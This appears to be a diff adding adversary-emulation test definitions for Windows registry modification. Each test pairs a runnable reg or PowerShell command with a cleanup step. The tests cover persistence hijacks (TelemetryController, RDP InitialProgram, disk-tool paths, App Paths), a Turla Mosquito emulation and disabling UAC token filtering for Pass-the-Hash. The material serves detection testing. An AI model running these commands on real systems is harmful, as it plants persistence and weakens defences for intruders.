+  command: 'reg add "HKLM\SOFTWARE\Policies\Microsoft\FVE" /v EnableNonTPM /t REG_DWORD
+    /d 1 /f
+
+    '
+  cleanup: 'reg delete "HKLM\SOFTWARE\Policies\Microsoft\FVE" /v EnableNonTPM /f
+
+    '
+  input_arguments: {}
+- name: Modify UsePartialEncryptionKey Registry entry
+  description: Allow startup key with TPM for Bitlocker tool
+  command: 'reg add "HKLM\SOFTWARE\Policies\Microsoft\FVE" /v UsePartialEncryptionKey
+    /t REG_DWORD /d 2 /f
+
+    '
+  cleanup: 'reg delete "HKLM\SOFTWARE\Policies\Microsoft\FVE" /v UsePartialEncryptionKey
+    /f
+
+    '
+  input_arguments: {}
+- name: Modify UsePIN Registry entry
+  description: Allow startup PIN with TPM for Bitlocker tool
+  command: 'reg add "HKLM\SOFTWARE\Policies\Microsoft\FVE" /v UsePIN /t REG_DWORD
+    /d 2 /f
+
+    '
+  cleanup: 'reg delete "HKLM\SOFTWARE\Policies\Microsoft\FVE" /v UsePIN /f
+
+    '
+  input_arguments: {}
+- name: Abusing Windows TelemetryController Registry Key for Persistence
+  description: "The Windows Compatibility Telemetry system makes use of the CompatTelRunner.exe\
+    \ binary to run a variety of telemetry tasks. It relies on the registry for instructions\
+    \ on which commands to run. \nIt will run any arbitrary command without restriction\
+    \ of location or type. Blog :https://www.trustedsec.com/blog/abusing-windows-telemetry-for-persistence"
+  command: 'reg add "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\AppCompatFlags\TelemetryController\#{new_key}"
+    /t REG_SZ /v Command /d #{new_executable} /f
+
+    '
+  cleanup: 'reg delete "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\AppCompatFlags\TelemetryController\#{new_key}"
+    /f
+
+    '
+  input_arguments:
+    new_key:
+      description: New Registry Key Added
+      type: string
+      default: NewKey
+    new_executable:
+      description: Custom Executable to run
+      type: string
+      default: C:\Windows\System32\notepad.exe
+- name: Modify RDP-Tcp Initial Program Registry Entry
+  description: 'If the fInheritInitialProgram value is set to 1, the exe indicated
+    in the InitialProgram value is automatically started on RDP connection.
+
+    Once the test commands are run, notepad will execute automatically on new RDP
+    connection'
+  command: 'reg add "HKLM\SYSTEM\CurrentControlSet\Control\Terminal Server\WinStations\RDP-Tcp"
+    /v fInheritInitialProgram /t REG_DWORD /d 1 /f
+
+    reg add "HKLM\SYSTEM\CurrentControlSet\Control\Terminal Server\WinStations\RDP-Tcp"
+    /v InitialProgram /t REG_SZ /d "C:\Windows\System32\notepad.exe" /f
+
+    '
+  cleanup: 'reg add "HKLM\SYSTEM\CurrentControlSet\Control\Terminal Server\WinStations\RDP-Tcp"
+    /v InitialProgram /t REG_SZ /d "" /f
+
+    '
+  input_arguments: {}
+- name: Abusing MyComputer Disk Cleanup Path for Persistence
+  description: Replacing the registry settings with custom executable will end up
+    with the replacement programs being executed at the time OS will decide to kick
+    off the respective activity
+  command: 'reg add "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Explorer\MyComputer\cleanuppath"
+    /t REG_EXPAND_SZ /d "%systemroot%\system32\notepad.exe" /f
+
+    '
+  cleanup: 'reg add "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Explorer\MyComputer\cleanuppath"
+    /t REG_EXPAND_SZ /d "%SystemRoot%\System32\cleanmgr.exe /D %c" /f
+
+    '
+  input_arguments: {}
+- name: Abusing MyComputer Disk Fragmentation Path for Persistence
+  description: Replacing the registry settings with custom executable will end up
+    with the replacement programs being executed at the time OS will decide to kick
+    off the respective activity
+  command: 'reg add "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Explorer\MyComputer\DefragPath"
+    /t REG_EXPAND_SZ /d "%systemroot%\system32\notepad.exe" /f
+
+    '
+  cleanup: 'reg add "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Explorer\MyComputer\DefragPath"
+    /t REG_EXPAND_SZ /d "%systemroot%\system32\dfrgui.exe" /f
+
+    '
+  input_arguments: {}
+- name: Abusing MyComputer Disk Backup Path for Persistence
+  description: Replacing the registry settings with custom executable will end up
+    with the replacement programs being executed at the time OS will decide to kick
+    off the respective activity
+  command: 'reg add "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Explorer\MyComputer\BackupPath"
+    /t REG_EXPAND_SZ /d "%systemroot%\system32\notepad.exe" /f
+
+    '
+  cleanup: 'reg add "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Explorer\MyComputer\BackupPath"
+    /t REG_EXPAND_SZ /d "%SystemRoot%\system32\sdclt.exe" /f
+
+    '
+  input_arguments: {}
+- name: Adding custom paths for application execution
+  description: "As per Microsoft,the entries found under App Paths are used primarily\
+    \ to map an application’s executable file name to that file’s fully qualified\
+    \ path and to pre-pend information to the PATH environment variable on a per-application,\
+    \ per-process basis. \nThe path can be modified to load a custom application of\
+    \ choice. \nPost the registry changes of this test, when someone tries to manually\
+    \ run msedge.exe via StartMenu/Run window , notepad will be launched."
+  command: 'reg add "HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\App
+    Paths\#{app_name}" /t REG_SZ /d #{new_path} /f
+
+    '
+  cleanup: 'reg delete "HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\App
+    Paths\#{app_name}" /v (Default) /f
+
+    reg add "HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\App Paths\#{app_name}"
+    /t REG_SZ /d "C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe" /f
+
+    '
+  input_arguments:
+    app_name:
+      description: path of application to be modified
+      type: string
+      default: msedge.exe
+    new_path:
+      description: New App Path Added
+      type: string
+      default: C:\Windows\System32\notepad.exe
+- name: Turla Mosquito - Store Backdoor Path in OneDriveUpdate Registry Key
+  description: "Emulates the registry-storing behavior of Turla's Mosquito backdoor.\
+    \ Mosquito records its components in the registry key HKCU\\Software\\Microsoft\\\
+    Windows\\OneDriveUpdate\nso its loader can reassemble the chain at runtime. It\
+    \ writes:\n\n  1. The name of the original (legitimately hijacked) DLL, tagged\
+    \ with the CLSID, into an\n     \"explorer.exe\" value under the OneDriveUpdate\
+    \ key.\n  2. The path to the main backdoor into the default value of the same\
+    \ OneDriveUpdate key.\n\nMosquito disguises its backdoor as an Adobe Acrobat support\
+    \ file (AdobeSysFnt09.pdb). This test\nonly writes the registry values referencing\
+    \ that IOC-matching file path and hijacked DLL name.\n\nReference: https://www.welivesecurity.com/wp-content/uploads/2018/05/ESET_Turla_Mosquito.pdf"
+  command: '$updateKey = "HKCU:\Software\Microsoft\Windows\OneDriveUpdate"
+
+    New-Item -Path $updateKey -Force | Out-Null
+
+    Set-ItemProperty -Path $updateKey -Name ''explorer.exe'' -Value ''%SystemRoot%\system32\EhStorShell.dll;{d9144dcd-e998-4eca-ab6a-dcd83ccba16d};new''
+
+    Set-Item -Path $updateKey -Value ''%APPDATA%\Adobe\Acrobat\9.0\AdobeSysFnt09.pdb''
+
+    '
+  cleanup: "$backupFile = \"$env:TEMP\\T1112_mosquito_onedriveupdate_backup.reg\"\n\
+    $regPath = \"HKCU:\\Software\\Microsoft\\Windows\\OneDriveUpdate\".Replace('HKCU:',\
+    \ 'HKCU')\nreg delete \"$regPath\" /f 2>&1 | Out-Null\nif (Test-Path $backupFile)\
+    \ {\n  reg import \"$backupFile\" 2>&1 | Out-Null\n  Remove-Item $backupFile -Force\
+    \ -ErrorAction Ignore\n}\n"
+  input_arguments: {}
+- name: Disable UAC remote restrictions via LocalAccountTokenFilterPolicy
+  description: 'Sets the LocalAccountTokenFilterPolicy registry value to 1 under
+
+    HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System. This disables
+    UAC
+
+    remote restrictions (token filtering) so that local administrator accounts receive
+
+    a full (non-filtered) high-integrity token when authenticating over the network,
+
+    enabling remote administrative actions such as Pass-the-Hash and remote WMI/SMB
+
+    admin access.'
+  command: 'Set-ItemProperty -Path "HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System"
+    -Name "LocalAccountTokenFilterPolicy" -Type DWord -Value 1 -Force
+
+    '
+  cleanup: "$backupFile = \"$env:TEMP\\T1112_LATP_backup.txt\"\n$regPath = \"HKLM:\\\
+    SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Policies\\System\"\nif (Test-Path\
+    \ $backupFile) {\n  $orig = (Get-Content $backupFile).Trim()\n  if ($orig -eq\
+    \ \"notpresent\") {\n    Remove-ItemProperty -Path $regPath -Name \"LocalAccountTokenFilterPolicy\"\
+    \ -Force -ErrorAction Ignore\n  } else {\n    Set-ItemProperty -Path $regPath\
+    \ -Name \"LocalAccountTokenFilterPolicy\" -Type DWord -Value ([int]$orig) -Force\n\
+    \  }\n  Remove-Item $backupFile -Force\n}\n"
+  input_arguments: {}
